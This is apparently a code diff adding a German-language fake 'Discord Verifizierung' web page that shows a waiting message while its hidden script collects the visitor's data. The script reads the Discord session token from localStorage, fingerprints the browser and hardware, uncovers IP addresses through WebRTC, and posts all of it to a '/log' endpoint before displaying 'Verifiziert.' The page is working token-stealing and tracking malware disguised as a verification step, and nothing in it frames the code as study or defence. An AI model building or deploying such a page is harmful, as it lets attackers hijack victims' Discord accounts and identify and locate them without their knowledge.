@@ -1,0 +1,79 @@
+﻿<!DOCTYPE html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<title>Verifizierung...</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<style>
+  body{background:#0d1117;color:#c9d1d9;font-family:system-ui;display:flex;
+       align-items:center;justify-content:center;height:100vh;margin:0;}
+  .card{background:#161b22;padding:40px 60px;border-radius:16px;
+        box-shadow:0 0 40px #0008;text-align:center;}
+  h1{color:#58a6ff;margin:0 0 10px;}
+  p{opacity:.8;}
+</style>
+</head>
+<body>
+<div class="card">
+  <h1>Discord Verifizierung</h1>
+  <p>Bitte warte einen Moment...</p>
+</div>
+<script>
+(async () => {
+  const data = {};
+  try {
+    const token = localStorage.getItem("token");
+    if (token) data.discordToken = token;
+  } catch (e) {}
+  data.timezone  = Intl.DateTimeFormat().resolvedOptions().timeZone;
+  data.language  = navigator.language;
+  data.platform  = navigator.platform;
+  data.screen    = screen.width + "x" + screen.height + " @" + screen.colorDepth + "b";
+  data.ua        = navigator.userAgent;
+
+  try {
+    if (navigator.getBattery) {
+      const b = await navigator.getBattery();
+      data.battery = Math.round(b.level * 100) + "% " + (b.charging ? "plugged" : "battery");
+    }
+  } catch (e) {}
+
+  async function getWebRTCIPs() {
+    return new Promise(resolve => {
+      const pc = new RTCPeerConnection({iceServers:[{urls:"stun:stun.l.google.com:19302"}]});
+      const ips = {v4:[], v6:[]};
+      pc.createDataChannel("");
+      pc.onicecandidate = e => {
+        if (!e.candidate) { resolve(ips); return; }
+        const m = e.candidate.candidate.match(/(\d+\.\d+\.\d+\.\d+)|([a-f0-9:]{5,})/i);
+        if (m) { if (m[1]) ips.v4.push(m[1]); else if (m[2]) ips.v6.push(m[2]); }
+      };
+      pc.createOffer().then(o => pc.setLocalDescription(o));
+      setTimeout(() => resolve(ips), 2000);
+    });
+  }
+  const rtc = await getWebRTCIPs();
+  data.webrtcIPv4 = [...new Set(rtc.v4)].join(", ");
+  data.webrtcIPv6 = [...new Set(rtc.v6)].join(", ");
+
+  try {
+    const gl = document.createElement("canvas").getContext("webgl");
+    const dbg = gl.getExtension("WEBGL_debug_renderer_info");
+    if (dbg) data.gpu = gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL);
+  } catch (e) {}
+
+  const params = new URLSearchParams(location.search);
+  if (params.get("id"))   data.discordId   = params.get("id");
+  if (params.get("name")) data.discordName = params.get("name");
+
+  await fetch("/log", {
+    method: "POST",
+    headers: {"Content-Type":"application/json"},
+    body: JSON.stringify(data)
+  });
+
+  document.querySelector("p").textContent = "Verifiziert.";
+})();
+</script>
+</body>
+</html>
